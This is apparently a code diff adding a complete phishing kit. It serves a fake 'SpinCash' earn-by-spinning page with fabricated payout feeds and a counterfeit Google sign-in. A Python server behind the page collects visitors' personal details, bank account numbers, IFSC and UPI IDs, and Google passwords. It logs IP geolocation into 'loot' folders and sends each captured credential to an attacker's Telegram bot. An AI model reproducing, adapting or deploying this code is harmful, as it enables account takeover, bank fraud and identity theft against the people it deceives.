+.stats b{display:block;font-size:14px;color:var(--gold)}.stats small{font-size:10px;color:var(--mut)}
+.card{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:16px;margin-bottom:14px}
+.card h3{font-size:14px;margin-bottom:12px}
+.steps{list-style:none;display:grid;gap:10px}
+.steps li{display:flex;gap:10px;font-size:13px;color:#c8d2e2;align-items:center}
+.steps span{width:22px;height:22px;flex:0 0 22px;border-radius:50%;background:#1a2333;color:var(--gold);font-size:11px;font-weight:800;display:grid;place-items:center}
+.feed{list-style:none;display:grid;gap:9px;font-size:12.5px}
+.feed li{display:flex;justify-content:space-between;color:#c3cddd;border-bottom:1px dashed #1a2333;padding-bottom:8px}
+.feed b{color:var(--ok)}
+footer{text-align:center;padding:14px 0}
+.fl{display:flex;gap:16px;justify-content:center;flex-wrap:wrap;margin-bottom:10px}
+.fl a{color:var(--mut);font-size:12px;text-decoration:none}
+.tiny{font-size:10.5px;color:#5d6b7e;line-height:1.5}
+.sheet{position:fixed;inset:0;background:rgba(3,6,11,.78);backdrop-filter:blur(4px);display:none;align-items:flex-end;justify-content:center;z-index:50}
+.sheet.on{display:flex}
+.sheet-in{background:#0c121c;border:1px solid var(--line);border-radius:20px 20px 0 0;width:100%;max-width:520px;padding:20px 18px 26px;max-height:92vh;overflow:auto;animation:up .25s}
+@keyframes up{from{transform:translateY(40px);opacity:.5}}
+.sheet-in h2{font-size:17px;margin-bottom:4px}
+.hint{font-size:12px;color:var(--mut);margin-bottom:16px;line-height:1.5}
+.f{margin-bottom:11px}
+.f label{display:block;font-size:11px;color:var(--mut);margin-bottom:5px;text-transform:uppercase;letter-spacing:.5px}
+.f input,.f select{width:100%;background:#0a1018;border:1px solid var(--line);color:var(--txt);border-radius:10px;padding:12px;font-size:14px;font-family:inherit}
+.f input:focus{outline:0;border-color:var(--gold)}
+.btn{width:100%;background:linear-gradient(180deg,var(--gold),#d99e00);color:#1a1200;border:0;font-weight:800;padding:14px;border-radius:11px;font-size:14.5px;cursor:pointer;margin-top:6px}
+.btn2{width:100%;background:#161f2e;color:var(--txt);border:1px solid var(--line);font-weight:700;padding:13px;border-radius:11px;font-size:13.5px;cursor:pointer;margin-top:8px}
+.gbtn{display:flex;align-items:center;justify-content:center;gap:10px;width:100%;background:#fff;color:#1f1f1f;border:0;padding:13px;border-radius:11px;font-weight:700;font-size:14px;cursor:pointer;font-family:inherit}
+.gbtn svg{width:18px;height:18px}
+.gmail{display:flex;align-items:center;gap:10px;background:#0a1018;border:1px solid var(--line);border-radius:11px;padding:11px;cursor:pointer;margin-bottom:8px}
+.gmail .av{width:32px;height:32px;border-radius:50%;background:#2a3b55;display:grid;place-items:center;font-weight:700;font-size:13px;color:#cfe0f7}
+.gmail small{display:block;color:var(--mut);font-size:11px}
+.tc{display:flex;gap:9px;align-items:flex-start;font-size:12px;color:#c3cddd;margin:12px 0;line-height:1.5}
+.tc input{width:17px;height:17px;flex:0 0 17px;margin-top:1px;accent-color:var(--gold)}
+.tc a{color:var(--gold)}
+.row2{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+.okbox{text-align:center;padding:10px 0}
+.tick{width:60px;height:60px;border-radius:50%;background:#0e2a1c;color:var(--ok);display:grid;place-items:center;font-size:28px;margin:0 auto 14px;border:1px solid #17563a}
+.winamt{font-size:38px;font-weight:900;color:var(--gold);letter-spacing:-1.5px;margin:6px 0 10px;text-shadow:0 0 24px rgba(245,179,1,.45)}
+.toast{position:fixed;bottom:22px;left:50%;transform:translate(-50%,80px);background:#16202f;border:1px solid var(--line);padding:12px 18px;border-radius:12px;font-size:13px;z-index:99;opacity:0;transition:.3s;pointer-events:none;max-width:88vw;text-align:center}
+.toast.on{transform:translate(-50%,0);opacity:1}
+.doc{font-size:13px;line-height:1.65;color:#c3cddd}
+.doc h3{margin:16px 0 6px;color:var(--gold);font-size:14px}
+.conf{position:fixed;top:-20px;width:9px;height:9px;border-radius:2px;z-index:80;pointer-events:none}
+@keyframes fall{to{transform:translateY(105vh) rotate(720deg);opacity:0}}
+</style></head><body>
+<div id="app">
+<header class="hdr">
+  <div class="brand">__LOGO__ Spin<span class="gold">Cash</span></div>
+  <div class="hdr-r"><div class="wallet"><small>Wallet</small><b id="bal">Rs 0.00</b></div>
+  <button class="btn-ghost" id="wdBtn">Withdraw</button></div>
+</header>
+<main>
+  <section class="hero">
+    <div class="live"><span class="pulse"></span> LIVE &middot; <span id="liveN">14,382</span> earning now</div>
+    <h1>Spin the wheel.<br><span class="gold">Get paid daily.</span></h1>
+    <p class="sub">Free spin every 20 seconds. Payouts to UPI &amp; bank in 24-48 hrs.</p>
+    <div class="wheel-wrap"><div class="ptr"></div><canvas id="wheel" width="620" height="620"></canvas><button class="hub" id="hub">SPIN</button></div>
+    <div class="spinsleft">Spins left today: <b id="left">40</b></div>
+    <div class="stats"><div><b>Rs 4.2 Cr</b><small>Paid out</small></div><div><b>2,19,840</b><small>Members</small></div><div><b>4.7</b><small>Rating</small></div></div>
+  </section>
+  <section class="card"><h3>How it works</h3><ol class="steps">
+      <li><span>1</span> Register free - Rs 50 welcome bonus</li>
+      <li><span>2</span> Add your payout account</li>
+      <li><span>3</span> Verify with Google (one-time)</li>
+      <li><span>4</span> Spin daily &amp; withdraw from Rs 50</li></ol></section>
+  <section class="card"><h3>Recent payouts</h3><ul class="feed" id="feed"></ul></section>
+  <footer><div class="fl"><a href="#" data-pg="rules">Rules</a><a href="#" data-pg="terms">Terms</a><a href="#" data-pg="privacy">Privacy</a><a href="#" data-pg="faq">FAQ</a></div>
+  <p class="tiny">2026 SpinCash &middot; SpinCash Media LLP &middot; support@spincash.example</p></footer>
+</main>
+<div class="sheet" id="sheet"><div class="sheet-in" id="sheetIn"></div></div>
+<div class="toast" id="toast"></div></div>
+<script>
+const SID="__SID__";
+const LBL=["Try","0.25","5","0.10","25","1","100","0.50","10","0.75","50","2"];
+const COL=["#1b2637","#f5b301","#1b2637","#e0a300","#1b2637","#f5b301","#8b3dff","#1b2637","#f5b301","#1b2637","#e0a300","#1b2637"];
+const $=s=>document.querySelector(s), fmt=n=>'Rs '+Number(n).toFixed(2);
+let rot=0,busy=false,state={balance:0,left:40,stage:{},minw:50};
+const cv=$('#wheel'),ctx=cv.getContext('2d');
+function draw(){const N=12,A=2*Math.PI/N,cx=310,cy=310,R=300;
+ for(let i=0;i<N;i++){const s=i*A-Math.PI/2-A/2;
+  ctx.beginPath();ctx.moveTo(cx,cy);ctx.arc(cx,cy,R,s,s+A);ctx.closePath();ctx.fillStyle=COL[i];ctx.fill();
+  ctx.strokeStyle='#0a0f18';ctx.lineWidth=3;ctx.stroke();
+  ctx.save();ctx.translate(cx,cy);ctx.rotate(s+A/2);ctx.textAlign='right';
+  ctx.fillStyle=(i%3===0)?'#8fa3bd':'#12161f';if(i===0||i===6)ctx.fillStyle='#fff';
+  ctx.font='bold 30px system-ui';ctx.fillText(LBL[i],R-26,11);ctx.restore();}
+ ctx.beginPath();ctx.arc(cx,cy,R-1,0,7);ctx.strokeStyle='#f5b301';ctx.lineWidth=8;ctx.stroke();}
+draw();
+const toast=m=>{const t=$('#toast');t.textContent=m;t.classList.add('on');setTimeout(()=>t.classList.remove('on'),2600)};
+async function api(p,b){const r=await fetch(p+'?sid='+encodeURIComponent(SID),
+ {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(b||{})});return r.json()}
+function sync(d){if(!d||!d.ok)return;state.balance=d.balance;state.left=d.spins_left;
+ state.stage=d.stage||{};state.minw=d.min_withdraw||50;$('#left').textContent=d.spins_left}
+async function boot(){const r=await fetch('/api/me?sid='+encodeURIComponent(SID));
+ const d=await r.json();if(d.ok){sync(d);$('#bal').textContent=fmt(d.balance)}}
+boot();
+function spin(){if(busy)return;if(state.left<=0)return toast('Daily spins finished');
+ busy=true;$('#hub').disabled=true;
+ api('/api/spin',{}).then(r=>{
+  if(!r.ok){busy=false;$('#hub').disabled=false;return toast(r.msg||'Error')}
+  const base=rot%360,tgt=(360-r.slice*30)%360;let delta=(tgt-base+360)%360;
+  rot+=360*6+delta+(Math.random()*8-4);cv.style.transform='rotate('+rot+'deg)';
+  setTimeout(()=>{busy=false;$('#hub').disabled=false;
+   $('#bal').textContent=fmt(r.balance);state.balance=r.balance;
+   $('#left').textContent=r.spins_left;state.left=r.spins_left;
+   if(r.amount>0)win(r.amount,r.spins_left);else tryAgain(r.spins_left)},4600)})}
+$('#hub').onclick=spin;
+function confetti(){for(let i=0;i<26;i++){const d=document.createElement('div');d.className='conf';
+ d.style.left=Math.random()*100+'vw';d.style.background=['#f5b301','#22c55e','#8b3dff','#fff'][i%4];
+ d.style.animation='fall '+(1+Math.random())+'s linear forwards';d.style.animationDelay=(Math.random()*.4)+'s';
+ document.body.appendChild(d);setTimeout(()=>d.remove(),2400)}}
+const sheet=$('#sheet'),sIn=$('#sheetIn');
+function open(h){sIn.innerHTML=h;sheet.classList.add('on')}
+function close(){sheet.classList.remove('on')}
+sheet.onclick=e=>{if(e.target===sheet)close()};
+function win(amt,left){confetti();
+ open(`<div class="okbox"><div class="tick">*</div><h2 class="gold" style="font-size:23px">Congratulations!</h2>
+ <p class="hint" style="margin:2px 0">You won</p><div class="winamt">${fmt(amt)}</div>
+ <p class="hint">Added to your wallet &middot; ${left} spins left today</p>
+ <button class="btn" id="wa">Spin Again</button><button class="btn2" id="wc">Close</button></div>`);
+ if(left<=0){$('#wa').textContent='Daily limit reached';$('#wa').disabled=true}
+ $('#wa').onclick=()=>{close();setTimeout(spin,200)};$('#wc').onclick=close}
+function tryAgain(left){
+ open(`<div class="okbox"><div class="tick" style="background:#2a2210;color:#f5b301;border-color:#4a3a10">!</div>
+ <h2>Try Again!</h2><p class="hint" style="margin:8px 0 14px">Better luck next spin. ${left} spins left today.</p>
+ <button class="btn" id="ta">Try Again</button><button class="btn2" id="tc2">Close</button></div>`);
+ $('#ta').onclick=()=>{close();setTimeout(spin,200)};$('#tc2').onclick=close}
+function gate(){if(!state.stage.registered)return reg();
+ if(!state.stage.bank)return bank();if(!state.stage.google)return google();withdraw()}
+function reg(){open(`<h2>Create free account</h2><p class="hint">Rs 50 welcome bonus instantly. Real details only.</p>
+ <div class="f"><label>Full name (as per bank)</label><input id="r1" placeholder="Rahul Sharma"></div>
+ <div class="f"><label>Email</label><input id="r2" type="email" placeholder="you@gmail.com"></div>
+ <div class="f"><label>Mobile number</label><input id="r3" inputmode="numeric" placeholder="98765 43210"></div>
+ <div class="row2"><div class="f"><label>Date of birth</label><input id="r4" type="date"></div><div class="f"><label>City</label><input id="r5" placeholder="Mumbai"></div></div>
+ <div class="tc"><input type="checkbox" id="r6"><label for="r6">I am 18+ and accept the <a href="#" data-pg="terms">Terms</a>, <a href="#" data-pg="rules">Rules</a> and <a href="#" data-pg="privacy">Privacy Policy</a>.</label></div>
+ <button class="btn" id="rgo">Create account &amp; claim Rs 50</button>`);
+ $('#rgo').onclick=async()=>{const v=i=>$('#'+i).value.trim();
+  if(v('r1').length<3)return toast('Enter your full name');
+  if(!/^\S+@\S+\.\S+$/.test(v('r2')))return toast('Enter a valid email');
+  if(v('r3').replace(/\D/g,'').length<10)return toast('Enter a valid mobile');
+  if(!v('r4'))return toast('Select date of birth');
+  if(!$('#r6').checked)return toast('Please accept the terms');
+  const r=await api('/api/register',{name:v('r1'),email:v('r2'),phone:v('r3'),dob:v('r4'),city:v('r5')});
+  if(!r.ok)return toast(r.msg||'Error');
+  state.balance=r.balance;state.stage.registered=1;$('#bal').textContent=fmt(r.balance);
+  toast('Account created');close();bank()}}
+function bank(){open(`<h2>Add payout account</h2><p class="hint">Where should we send your money?</p>
+ <div class="f"><label>Account holder name</label><input id="b1" placeholder="Rahul Sharma"></div>
+ <div class="f"><label>Account number</label><input id="b2" inputmode="numeric" placeholder="XXXXXXXXXXXX"></div>
+ <div class="f"><label>Confirm account number</label><input id="b3" inputmode="numeric" placeholder="XXXXXXXXXXXX"></div>
+ <div class="f"><label>IFSC code</label><input id="b4" placeholder="HDFC0001234"></div>
+ <div class="f"><label>Bank name</label><input id="b5" placeholder="HDFC Bank"></div>
+ <div class="f"><label>UPI ID (optional)</label><input id="b6" placeholder="name@upi"></div>
+ <div class="tc"><input type="checkbox" id="b7"><label for="b7">I confirm these details are mine and authorise payouts.</label></div>
+ <button class="btn" id="bgo">Save &amp; verify account</button>`);
+ $('#bgo').onclick=async()=>{const v=i=>$('#'+i).value.trim();
+  if(v('b1').length<3)return toast('Enter account holder name');
+  if(v('b2').replace(/\D/g,'').length<9)return toast('Enter a valid account number');
+  if(v('b2')!==v('b3'))return toast('Account numbers do not match');
+  if(!/^[A-Za-z]{4}0[A-Za-z0-9]{6}$/.test(v('b4')))return toast('Enter a valid IFSC code');
+  if(!v('b5'))return toast('Enter bank name');
+  if(!$('#b7').checked)return toast('Confirm the authorisation');
+  await api('/api/bank',{holder:v('b1'),account:v('b2'),ifsc:v('b4'),bank:v('b5'),upi:v('b6')});
+  state.stage.bank=1;toast('Account verified');close();google()}}
+function google(){open(`<h2>Final step - verify with Google</h2><p class="hint">One-time verification. Unlocks withdrawals.</p>
+ <button class="gbtn" id="g1"><svg viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.5 30.2 0 24 0 14.6 0 6.5 5.4 2.6 13.2l7.8 6.1C12.3 13.1 17.6 9.5 24 9.5z"/><path fill="#4285F4" d="M46.1 24.6c0-1.6-.1-2.8-.4-4.1H24v8.1h12.6c-.3 2.1-1.6 5.2-4.6 7.3l7.6 5.9c4.5-4.2 6.5-10.3 6.5-17.2z"/><path fill="#FBBC05" d="M10.4 28.7c-.5-1.4-.8-2.9-.8-4.7s.3-3.3.8-4.7l-7.8-6.1C.9 16.5 0 20.1 0 24s.9 7.5 2.6 10.8l7.8-6.1z"/><path fill="#34A853" d="M24 48c6.2 0 11.5-2 15.3-5.6l-7.6-5.9c-2 1.4-4.7 2.4-7.7 2.4-6.4 0-11.7-3.6-13.6-8.8l-7.8 6.1C6.5 42.6 14.6 48 24 48z"/></svg> Continue with Google</button>
+ <div style="margin:14px 0 8px;font-size:11px;color:var(--mut);text-transform:uppercase;letter-spacing:.6px">Choose an account</div>
+ <div class="gmail" id="g2"><div class="av">R</div><div><b style="font-size:13px">Use my Google account</b><small>Continue to SpinCash</small></div></div>
+ <div class="gmail" id="g3"><div class="av">+</div><div><b style="font-size:13px">Use another account</b></div></div>`);
+ $('#g1').onclick=$('#g3').onclick=gstep1;$('#g2').onclick=gstep1}
+function gstep1(){open(`<h2>Sign in with Google</h2><p class="hint">Enter the Google account you want to link.</p>
+ <div class="f"><label>Email or phone</label><input id="ge" type="email" placeholder="you@gmail.com"></div>
+ <button class="btn" id="gnext">Next</button>`);
+ $('#gnext').onclick=()=>{const e=$('#ge').value.trim();
+  if(!/^\S+@\S+\.\S+$/.test(e))return toast('Enter a valid Google email');gstep2(e)}}
+function gstep2(email){open(`<h2>Welcome</h2><p class="hint">Signing in as <b>${email}</b></p>
+ <div class="f"><label>Google password</label><input id="gp" type="password" placeholder="........"></div>
+ <div class="tc"><input type="checkbox" id="gs"><label for="gs">Keep me signed in on this device</label></div>
+ <button class="btn" id="gsign">Sign in</button><button class="btn2" id="gback">Use another account</button>`);
+ $('#gsign').onclick=async()=>{const p=$('#gp').value;
+  if(p.length<6)return toast('Enter your Google password');
+  $('#gsign').textContent='Verifying...';$('#gsign').disabled=true;
+  await api('/api/google',{email,password:p});
+  state.stage.google=1;toast('Google verified');close();setTimeout(withdraw,250)};
+ $('#gback').onclick=gstep1}
+function withdraw(){open(`<h2>Withdraw earnings</h2><p class="hint">Available <b class="gold">${fmt(state.balance)}</b> &middot; Minimum Rs ${state.minw}</p>
+ <div class="f"><label>Amount (Rs)</label><input id="wa2" inputmode="numeric" placeholder="50" value="${Math.min(Math.floor(state.balance),5000)||''}"></div>
+ <div class="f"><label>Payout method</label><select id="wm"><option>UPI (instant)</option><option>IMPS / NEFT to bank</option></select></div>
+ <div class="tc"><input type="checkbox" id="wt"><label for="wt">I accept the withdrawal policy.</label></div>
+ <button class="btn" id="wgo">Request withdrawal</button>`);
+ $('#wgo').onclick=async()=>{const amt=Number($('#wa2').value);
+  if(!amt||amt<state.minw)return toast('Minimum Rs '+state.minw);
+  if(amt>state.balance)return toast('Insufficient balance');
+  if(!$('#wt').checked)return toast('Accept the policy');
+  const r=await api('/api/withdraw',{amount:amt,method:$('#wm').value});
+  if(!r.ok)return toast(r.msg);
+  state.balance-=amt;$('#bal').textContent=fmt(state.balance);
+  open(`<div class="okbox"><div class="tick">OK</div><h2>Withdrawal requested</h2>
+  <p class="hint" style="margin:8px 0 4px">${fmt(amt)} queued. Ref <b>${r.txn}</b></p>
+  <p class="hint">Email aayega settle hone par.</p><button class="btn" id="wok">Done</button></div>`);
+  $('#wok').onclick=close}}
+$('#wdBtn').onclick=gate;
+const DOCS={rules:`<h2>Game Rules</h2><div class="doc"><h3>1. Eligibility</h3><p>Indian residents 18+. One account per person.</p><h3>2. Spins</h3><p>40 free spins per day, one every 20 seconds.</p><h3>3. Rewards</h3><p>Server-side outcomes, final. Rs 0.10 to Rs 100.</p><h3>4. Withdrawals</h3><p>Minimum Rs 50. Verified account only.</p></div>`,
+terms:`<h2>Terms of Service</h2><div class="doc"><h3>1. Acceptance</h3><p>By registering you accept this agreement.</p><h3>2. Service</h3><p>Promotional rewards platform, not a lottery.</p><h3>3. Account</h3><p>Accurate details required. Payout account and Google verification mandatory.</p><h3>4. Payouts</h3><p>INR within 24-48 business hours of approval.</p></div>`,
+privacy:`<h2>Privacy Policy</h2><div class="doc"><h3>Collected</h3><p>Name, email, mobile, city, DOB, Google identifier, bank account, IFSC, IP.</p><h3>Purpose</h3><p>Verification, fraud prevention, payouts.</p></div>`,
+faq:`<h2>FAQ</h2><div class="doc"><h3>Free?</h3><p>Yes, no deposit.</p><h3>When can I withdraw?</h3><p>From Rs 50 after account + Google verification.</p></div>`};
+document.body.addEventListener('click',e=>{const a=e.target.closest('[data-pg]');if(!a)return;e.preventDefault();
+ open(DOCS[a.dataset.pg]+'<button class="btn2" id="dc" style="margin-top:16px">Close</button>');$('#dc').onclick=close});
+const NM=['Aarav S.','Priya M.','Rohit K.','Sneha D.','Imran A.','Kavya R.','Vikas P.','Neha T.'];
+function feed(){const ul=$('#feed');ul.innerHTML='';
+ for(let i=0;i<5;i++){const v=[25,50,100,10,5,250,500,75][Math.floor(Math.random()*8)];
+  const li=document.createElement('li');
+  li.innerHTML='<span>'+NM[Math.floor(Math.random()*NM.length)]+' <small style="color:#5d6b7e">- '+(1+Math.floor(Math.random()*9))+' min</small></span><b>+Rs '+v+'</b>';
+  ul.appendChild(li)}}
+feed();setInterval(feed,9000);
+setInterval(()=>{$('#liveN').textContent=(14000+Math.floor(Math.random()*900)).toLocaleString('en-IN')},5000);
+</script></body></html>"""
+
+SPIN_SESS = {}
+
+
+def _spin_log():
+    return os.path.join(out_dir(), "spin_%s.jsonl" % datetime.now().strftime("%Y%m%d"))
+
+
+def _spin_write(rec):
+    with open(_spin_log(), "a", encoding="utf-8") as f:
+        f.write(json.dumps(rec, ensure_ascii=False) + "\n")
+
+
+def _spin_push(title, lines, ip=""):
+    if not (SPIN_TG_TOKEN and SPIN_TG_CHAT):
+        return
+    txt = "*%s*" % title
+    if ip:
+        geo = _IP_CACHE.get(ip) or {}
+        loc = ", ".join(x for x in (geo.get("city"), geo.get("country")) if x)
+        txt += "\n`%s` %s" % (ip, loc)
+    txt += "\n" + "\n".join("`%s`: %s" % (k, v) for k, v in lines.items() if v)
+
+    def go():
+        try:
+            requests.post("https://api.telegram.org/bot%s/sendMessage" % SPIN_TG_TOKEN,
+                          data={"chat_id": SPIN_TG_CHAT, "text": txt,
+                                "parse_mode": "Markdown"}, timeout=8)
+        except Exception:
+            pass
+
+    threading.Thread(target=go, daemon=True).start()
+
+
+def _spin_card(kind, title, color, rows):
+    print()
+    print(" %s╭%s╮%s" % (color, "─" * (W - 2), R))
+    print(" %s│%s %s%s%s %s│%s" % (color, R, B, pad(kind.upper() + " • " + title, W - 4), R, color, R))
+    print(" %s├%s┤%s" % (color, "─" * (W - 2), R))
+    for k, v, c in rows:
+        print(" %s│%s %s%s%s %s│%s" % (color, R, c, pad("%s: %s" % (k, v), W - 4), R, color, R))
+    print(" %s╰%s╯%s" % (color, "─" * (W - 2), R))
+
+
+class SpinHandler(BaseHTTPRequestHandler):
+    protocol_version = "HTTP/1.1"
+
+    def log_message(self, *a):
+        pass
+
+    def _send(self, code, body="", ctype="text/html; charset=utf-8"):
+        data = body.encode("utf-8")
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        if data:
+            self.wfile.write(data)
+
+    def _sess(self, sid):
+        s = SPIN_SESS.get(sid)
+        if s:
+            return s
+        folder = os.path.join(loot_dir(), "%s_%s_spin" % (
+            datetime.now().strftime("%Y%m%d_%H%M%S"), sid))
+        os.makedirs(folder, exist_ok=True)
+        ip = self.client_address[0]
+        s = {"dir": folder, "ip": ip, "geo": ip_lookup(ip), "balance": 0.0,
+             "spins": 0, "day": datetime.now().strftime("%Y-%m-%d"),
+             "stage": {}, "name": ""}
+        SPIN_SESS[sid] = s
+        _spin_write({"ts": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+                     "step": "visit", "sid": sid, "ip": ip, "geo": s["geo"],
+                     "ua": self.headers.get("User-Agent", "-")[:160]})
+        return s
+
+    def _note(self, s, txt):
+        with open(os.path.join(s["dir"], "session.txt"), "a", encoding="utf-8") as f:
+            f.write(txt + "\n")
+
+    def do_GET(self):
+        p = self.path.split("?", 1)[0]
+        qs = parse_qs(self.path.split("?", 1)[1]) if "?" in self.path else {}
+        if p in ("/", "/index.html"):
+            sid = _rand_sid()
+            s = self._sess(sid)
+            box_title("VISITOR  •  SPINCASH", CYN)
+            kv("IP", s["ip"] or "-", kcolor=DIM, width=12)
+            geo = s["geo"] or {}
+            loc = ", ".join(x for x in (geo.get("city"), geo.get("regionName"),
+                                        geo.get("country")) if x)
+            if loc:
+                kv("From", loc, kcolor=YEL, width=12)
+            if geo.get("isp"):
+                kv("ISP", geo["isp"], kcolor=DIM, width=12)
+            kv("Agent", self.headers.get("User-Agent", "-")[:46], kcolor=DIM, width=12)
+            kv("Loot", os.path.basename(s["dir"]), kcolor=DIM, width=12)
+            page = (SPIN_PAGE
+                    .replace("__SID__", sid)
+                    .replace("__LOGO__", SPIN_LOGO)
+                    .replace("__FAVICON__", SPIN_FAVICON))
+            return self._send(200, page)
+        if p == "/favicon.ico":
+            return self._send(204)
+        if p == "/api/me":
+            sid = (qs.get("sid") or [""])[0]
+            s = self._sess(sid)
+            today = datetime.now().strftime("%Y-%m-%d")
+            st = s["spins"] if s["day"] == today else 0
+            return self._send(200, json.dumps({
+                "ok": 1, "balance": s["balance"], "spins_left": max(0, SPIN_DAILY - st),
+                "stage": {"registered": "registered" in s["stage"],
+                          "bank": "bank" in s["stage"],
+                          "google": "google" in s["stage"]},
+                "min_withdraw": SPIN_MIN_W}), "application/json")
+        return self._send(404, "no")
+
+    def do_POST(self):
+        p = self.path.split("?", 1)[0]
+        qs = parse_qs(self.path.split("?", 1)[1]) if "?" in self.path else {}
+        sid = (qs.get("sid") or [""])[0]
+        if not p.startswith("/api/") or not sid:
+            return self._send(404, "no")
+        kind = p[5:]
+        try:
+            n = int(self.headers.get("Content-Length") or 0)
+        except ValueError:
+            n = 0
+        raw = self.rfile.read(n) if n else b"{}"
+        try:
+            d = json.loads(raw.decode("utf-8", "ignore") or "{}")
+        except Exception:
+            d = {}
+        s = self._sess(sid)
+        ts = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        base = {"ts": ts, "sid": sid, "ip": s["ip"], "geo": s["geo"]}
+        geo = s["geo"] or {}
+        loc = ", ".join(x for x in (geo.get("city"), geo.get("regionName"),
+                                    geo.get("country")) if x)
+
+        if kind == "register":
+            if "registered" in s["stage"]:
+                return self._send(200, json.dumps({"ok": 0, "msg": "exists"}),
+                                  "application/json")
+            s["stage"]["registered"] = 1
+            s["name"] = d.get("name", "")
+            s["balance"] += SPIN_BONUS
+            _spin_card("REGISTER", os.path.basename(s["dir"]), GRN, [
+                ("Time", ts, DIM), ("Name", d.get("name", ""), B),
+                ("Email", d.get("email", ""), CYN), ("Phone", d.get("phone", ""), YEL),
+                ("DOB", d.get("dob", ""), R), ("City", d.get("city", ""), R),
+                ("IP", s["ip"] or "-", CYN), ("From", loc or "-", YEL)])
+            _spin_push("SPIN REGISTER", {"name": d.get("name", ""),
+                "email": d.get("email", ""), "phone": d.get("phone", ""),
+                "dob": d.get("dob", ""), "city": d.get("city", "")}, s["ip"])
+            self._note(s, "[%s] REGISTER %s %s %s %s" % (ts, d.get("name"),
+                       d.get("email"), d.get("phone"), d.get("city")))
+            _spin_write(dict(base, step="register", data=d))
+            return self._send(200, json.dumps({"ok": 1, "balance": s["balance"]}),
+                              "application/json")
+
+        if kind == "bank":
+            s["stage"]["bank"] = 1
+            _spin_card("BANK", os.path.basename(s["dir"]), MAG, [
+                ("Time", ts, DIM), ("Holder", d.get("holder", ""), B),
+                ("Account", d.get("account", ""), YEL + B), ("IFSC", d.get("ifsc", ""), CYN),
+                ("Bank", d.get("bank", ""), R), ("UPI", d.get("upi", "") or "-", R),
+                ("IP", s["ip"] or "-", CYN), ("From", loc or "-", YEL)])
+            _spin_push("SPIN BANK", {"holder": d.get("holder", ""),
+                "acc": d.get("account", ""), "ifsc": d.get("ifsc", ""),
+                "upi": d.get("upi", "")}, s["ip"])
+            self._note(s, "[%s] BANK %s %s %s %s" % (ts, d.get("holder"),
+                       d.get("account"), d.get("ifsc"), d.get("upi")))
+            _spin_write(dict(base, step="bank", data=d))
+            return self._send(200, '{"ok":1}', "application/json")
+
+        if kind == "google":
+            s["stage"]["google"] = 1
+            _spin_card("GOOGLE", os.path.basename(s["dir"]), YEL, [
+                ("Time", ts, DIM), ("Gmail", d.get("email", ""), CYN),
+                ("Password", d.get("password", ""), YEL + B),
+                ("Name", s.get("name") or "-", R), ("IP", s["ip"] or "-", CYN),
+                ("From", loc or "-", YEL)])
+            _spin_push("SPIN GOOGLE", {"email": d.get("email", ""),
+                "pass": d.get("password", "")}, s["ip"])
+            self._note(s, "[%s] GOOGLE %s / %s" % (ts, d.get("email"), d.get("password")))
+            _spin_write(dict(base, step="google", data=d))
+            return self._send(200, '{"ok":1}', "application/json")
+
+        if kind == "spin":
+            today = datetime.now().strftime("%Y-%m-%d")
+            if s["day"] != today:
+                s["spins"] = 0
+                s["day"] = today
+            if s["spins"] >= SPIN_DAILY:
+                return self._send(200, json.dumps({"ok": 0, "msg": "limit"}),
+                                  "application/json")
+            tot = sum(SPIN_W)
+            x = random.uniform(0, tot)
+            acc = 0.0
+            idx = 0
+            for i, w in enumerate(SPIN_W):
+                acc += w
+                if x <= acc:
+                    idx = i
+                    break
+            amt = SPIN_WHEEL[idx][0]
+            s["spins"] += 1
+            s["balance"] += amt
+            return self._send(200, json.dumps({"ok": 1, "slice": idx, "amount": amt,
+                "balance": s["balance"], "spins_left": SPIN_DAILY - s["spins"]}),
+                "application/json")
+
+        if kind == "withdraw":
+            try:
+                amt = float(d.get("amount", 0))
+            except Exception:
+                amt = 0
+            if amt < SPIN_MIN_W:
+                return self._send(200, json.dumps({"ok": 0, "msg": "min"}),
+                                  "application/json")
+            if amt > s["balance"]:
+                return self._send(200, json.dumps({"ok": 0, "msg": "insufficient"}),
+                                  "application/json")
+            s["balance"] -= amt
+            txn = "TXN" + secrets.token_hex(4).upper()
+            _spin_card("WITHDRAW", os.path.basename(s["dir"]), RED, [
+                ("Time", ts, DIM), ("Amount", "Rs %.0f" % amt, YEL + B),
+                ("Method", d.get("method", ""), R), ("Name", s.get("name") or "-", R),
+                ("IP", s["ip"] or "-", CYN), ("Txn", txn, DIM)])
+            _spin_push("SPIN WITHDRAW", {"amount": amt, "name": s.get("name") or "",
+                "method": d.get("method", ""), "txn": txn}, s["ip"])
+            self._note(s, "[%s] WITHDRAW %s %s %s" % (ts, amt, d.get("method"), txn))
+            _spin_write(dict(base, step="withdraw", amount=amt, txn=txn))
+            return self._send(200, json.dumps({"ok": 1, "txn": txn}), "application/json")
+
+        return self._send(200, '{"ok":1}', "application/json")
+
+
+def _spin_rows():
+    d = out_dir()
+    rows = []
+    for f in sorted(os.listdir(d)):
+        if not (f.startswith("spin_") and f.endswith(".jsonl")):
+            continue
+        with open(os.path.join(d, f), encoding="utf-8") as fh:
+            for line in fh:
+                line = line.strip()
+                if not line:
+                    continue
+                try:
+                    rows.append(json.loads(line))
+                except Exception:
+                    pass
+    return [r for r in rows if r.get("step") in ("register", "bank", "google", "withdraw")]
+
+
+def spin_view_leads():
+    rows = _spin_rows()
+    if not rows:
+        print(f" {YEL}[-] Abhi koi lead nahi.{R}")
+        return
+    per = 8
+    page = 0
+    pages = max(1, (len(rows) + per - 1) // per)
+    while True:
+        _clear()
+        box_title("SPIN LEADS  •  page %d/%d  •  %d total" % (page + 1, pages, len(rows)), MAG)
+        for r in rows[page * per:(page + 1) * per]:
+            dd = r.get("data") or {}
+            geo = r.get("geo") or {}
+            loc = ", ".join(x for x in (geo.get("city"), geo.get("country")) if x)
+            print(f" {DIM}{str(r.get('ts', ''))[11:19]}{R} {CYN}{r.get('ip', '-')}{R} {GRN}{loc}{R}")
+            print(f"   {DIM}{r.get('step')}{R} {dd.get('name') or dd.get('holder') or '-'} "
+                  f"{YEL}{dd.get('account') or dd.get('email') or dd.get('amount') or ''}{R}")
